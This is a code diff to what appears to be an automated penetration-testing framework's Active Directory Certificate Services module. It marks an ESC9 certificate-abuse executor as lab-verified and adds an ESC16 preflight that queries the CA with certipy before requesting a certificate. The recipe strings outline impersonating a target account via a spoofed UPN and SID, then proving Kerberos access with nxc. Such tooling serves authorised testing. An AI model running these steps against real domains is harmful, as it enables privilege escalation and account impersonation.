@@ -6,14 +6,19 @@ request alone is not proof. Authentication output must name the requested SAN
 URL SID and mapped principal, with no conflicting security-extension SID; the
 issued ticket must then authenticate to the target host. The operator supplies
 the target SID because the current finding schema does not carry it reliably.
-Both paths remain recipe-known until exercised against the lab.
+ESC9 was proved against GOAD on 2026-11-29. ESC16 additionally requires a
+CA-level disabled-SID-extension marker before a request is attempted.
 """
 from __future__ import annotations
 
+import json
 import re
+import tempfile
+from pathlib import Path
 
-from ..recommend import ParamSpec
+from ..recommend import ParamSpec, values
 from ._adcs_request_common import ADCSRequestExecutor
+from .base import StepRecord, redact_argv
 
 
 _SID = re.compile(r"^S-1-5-21-(?:\d+-){3}\d+$", re.I)
@@ -57,9 +62,10 @@ class _WeakMappingExecutor(ADCSRequestExecutor):
 
 class ADCSESC9Executor(_WeakMappingExecutor):
     technique = "ADCS-ESC9"
+    verified_recipe = True
     template_default = "ESC9"
     template_description = "Enrollable client-auth template with NoSecurityExtension."
-    recipe_ref = ("UNVERIFIED ADCS-ESC9 + ESC6: certipy req -template <NoSecurityExtension> "
+    recipe_ref = ("GOAD-verified ADCS-ESC9 + ESC6: certipy req -template <NoSecurityExtension> "
                   "-upn <target> -sid <target SID>; auth must show SAN URL SID and "
                   "mapped target principal; nxc -k proves ticket-backed access; "
                   "destroy issued key material")
@@ -73,3 +79,41 @@ class ADCSESC16Executor(_WeakMappingExecutor):
                   "-upn <target> -sid <target SID>; auth must show SAN URL SID and "
                   "mapped target principal; nxc -k proves ticket-backed access; "
                   "destroy issued key material")
+
+    def steps_preview(self, ctx, finding, params):
+        return ["certipy-ad find -json (require CA-wide ESC16 flag)"] + super().steps_preview(
+            ctx, finding, params)
+
+    def execute(self, ctx, finding, params):
+        """Require the CA-wide ESC16 flag; a V1 template alone is not ESC16."""
+        cfg = ctx.config
+        v = values(params)
+        argv = ["certipy-ad", "find", *self._op_auth_argv(cfg),
+                "-dc-ip", cfg.dc_ip, "-target", cfg.dc_ip,
+                "-json", "-output", "ca-preflight"]
+        if v.get("ldap_scheme"):
+            argv += ["-ldap-scheme", v["ldap_scheme"]]
+        with tempfile.TemporaryDirectory(prefix="adcs-esc16-") as folder:
+            res = ctx.runner.run(argv, timeout=cfg.tool_timeout_s, cwd=folder)
+            try:
+                data = json.loads((Path(folder) / "ca-preflight_Certipy.json").read_text())
+                authorities = data["Certificate Authorities"].values()
+                flag_present = any(
+                    isinstance(ca, dict)
+                    and ca.get("CA Name", "").casefold() == v["ca"].casefold()
+                    and isinstance(ca.get("[!] Vulnerabilities"), dict)
+                    and "ESC16" in ca["[!] Vulnerabilities"]
+                    for ca in authorities)
+            except (OSError, KeyError, TypeError, ValueError):
+                flag_present = False
+        step = StepRecord(name="ca_esc16_preflight", ok=flag_present,
+                          argv_display=redact_argv(argv), returncode=res.returncode)
+        if not flag_present:
+            return self._artifact(
+                [step], {"classifier": "not_required", "op": None},
+                {"applied": False, "rollback": {"performed": False,
+                                               "method": None, "verified": False}},
+                None, False, ["ca_esc16_flag_unconfirmed"])
+        artifact = super().execute(ctx, finding, params)
+        artifact["steps"].insert(0, step.as_step())
+        return artifact
